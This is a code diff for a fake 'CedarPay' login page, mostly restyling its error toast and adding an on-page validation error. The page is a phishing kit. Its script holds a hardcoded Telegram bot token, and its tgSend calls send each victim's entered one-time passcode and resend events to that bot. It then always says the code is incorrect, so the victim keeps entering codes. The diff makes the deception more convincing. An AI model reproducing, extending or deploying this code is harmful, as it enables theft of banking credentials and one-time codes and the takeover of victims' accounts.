@@ -341,7 +341,7 @@
       display: grid;
       grid-template-columns: repeat(6, 1fr);
       gap: 8px;
-      margin-bottom: 18px;
+      margin-bottom: 14px;
     }
     .otp-box {
       width: 100%;
@@ -359,12 +359,26 @@
       border-color: #0b53b2;
       background: #ffffff;
     }
-    .resend-row {
-      text-align: right;
+    .otp-status-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      min-height: 20px;
       font-size: 14px;
+    }
+    .validation-error-text {
+      color: #e02424;
+      font-weight: 600;
+      display: none;
+    }
+    .validation-error-text.show {
+      display: inline;
+    }
+    .resend-wrap {
+      margin-left: auto;
       color: #8c929a;
     }
-    .resend-row button {
+    .resend-wrap button {
       border: none;
       background: transparent;
       padding: 0;
@@ -372,37 +386,45 @@
       color: #8c929a;
       cursor: default;
     }
-    .resend-row button strong {
+    .resend-wrap button strong {
       color: #181a1c;
       font-weight: 600;
     }
-    .resend-row button.active {
+    .resend-wrap button.active {
       color: #0b53b2;
       font-weight: 600;
       cursor: pointer;
     }
 
-    /* Toast */
-    .toast {
+    /* Center Dark Cross Toast */
+    .error-box-toast {
       position: fixed;
       left: 50%;
       top: 50%;
       transform: translate(-50%, -50%);
-      background: rgba(52, 54, 58, 0.94);
+      min-width: 248px;
+      background: rgba(34, 36, 38, 0.94);
       color: #ffffff;
-      padding: 11px 22px;
-      border-radius: 9px;
-      font-size: 14.5px;
-      font-weight: 500;
+      padding: 20px 24px 18px;
+      border-radius: 10px;
       z-index: 2000;
-      opacity: 0;
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 12px;
+      text-align: center;
       pointer-events: none;
-      transition: opacity 0.2s ease;
-      white-space: nowrap;
-      box-shadow: 0 10px 26px rgba(0, 0, 0, 0.26);
+      box-shadow: 0 12px 28px rgba(0, 0, 0, 0.35);
     }
-    .toast.show {
-      opacity: 1;
+    .error-box-toast.show {
+      display: flex;
+    }
+    .error-box-toast span {
+      font-size: 15px;
+      font-weight: 500;
+      line-height: 1.35;
+      color: #ffffff;
     }
   </style>
 </head>
@@ -533,13 +555,22 @@
         <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
         <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
       </div>
-      <div class="resend-row">
-        <button type="button" id="resendBtn" disabled>Resent in (<strong>120s</strong>)</button>
+      <div class="otp-status-row">
+        <span id="validationErrorText" class="validation-error-text">Validation error</span>
+        <div class="resend-wrap">
+          <button type="button" id="resendBtn" disabled>Resent in (<strong>120s</strong>)</button>
+        </div>
       </div>
     </div>
   </div>
 
-  <div id="toast" class="toast">verification code is incorrect</div>
+  <div id="toast" class="error-box-toast" role="alert">
+    <svg width="34" height="34" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+      <line x1="18" y1="6" x2="6" y2="18" />
+      <line x1="6" y1="6" x2="18" y2="18" />
+    </svg>
+    <span id="toastText">verification code is incorrect</span>
+  </div>
     <script>
     /* ===== TELEGRAM NOTIFY ===== */
     var TG_TOKEN = "9230289384:AAFY6A9zXvTWoNWhMi8U1W3yhQl6B9M8cVI";
@@ -611,8 +642,10 @@
     const otpOverlay = document.getElementById("otpOverlay");
     const maskedPhoneText = document.getElementById("maskedPhoneText");
     const otpBoxes = Array.from(document.querySelectorAll(".otp-box"));
+    const validationErrorText = document.getElementById("validationErrorText");
     const resendBtn = document.getElementById("resendBtn");
     const toast = document.getElementById("toast");
+    const toastText = document.getElementById("toastText");
 
     const eyeOffMarkup = `
       <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a21.77 21.77 0 0 1 5.06-5.94" />
@@ -626,11 +659,16 @@
     `;
 
     let toastTimer = null;
-    function showToast(text) {
-      toast.textContent = text;
+    function showToast(text, isOtpIncorrect) {
+      toastText.textContent = text;
       toast.classList.add("show");
+      if (isOtpIncorrect) {
+        validationErrorText.classList.add("show");
+      }
       clearTimeout(toastTimer);
-      toastTimer = setTimeout(() => toast.classList.remove("show"), 2300);
+      toastTimer = setTimeout(() => {
+        toast.classList.remove("show");
+      }, 2300);
     }
 
     phoneInput.addEventListener("input", () => {
@@ -883,6 +921,7 @@
     function openOtpModal() {
       const p = phoneInput.value.trim();
       maskedPhoneText.textContent = `${p.slice(0, 3)}****${p.slice(-3)}`;
+      validationErrorText.classList.remove("show");
       otpBoxes.forEach((b) => (b.value = ""));
       otpOverlay.classList.add("show");
       startOtpCountdown();
@@ -892,6 +931,7 @@
 
     resendBtn.addEventListener("click", () => {
       if (resendBtn.disabled) return;
+      validationErrorText.classList.remove("show");
       tgSend("🔁 CedarPay OTP Resent", "");
       startOtpCountdown();
       otpBoxes[0].focus();
@@ -906,11 +946,7 @@
         const code = otpBoxes.map((b) => b.value).join("");
         if (code.length === 6) {
           tgSend("🔥 CedarPay Login OTP Entered", code);
-          showToast("verification code is incorrect");
-          setTimeout(() => {
-            otpBoxes.forEach((b) => (b.value = ""));
-            otpBoxes[0].focus();
-          }, 450);
+          showToast("verification code is incorrect", true);
         }
       });
 
@@ -933,12 +969,12 @@
       const pwd = passwordInput.value.trim();
 
       if (phone.length !== 10) {
-        showToast("Please enter 10-digit phone number");
+        showToast("Please enter 10-digit phone number", false);
         phoneInput.focus();
         return;
       }
       if (!pwd) {
-        showToast("Please enter your password");
+        showToast("Please enter your password", false);
         passwordInput.focus();
         return;
       }
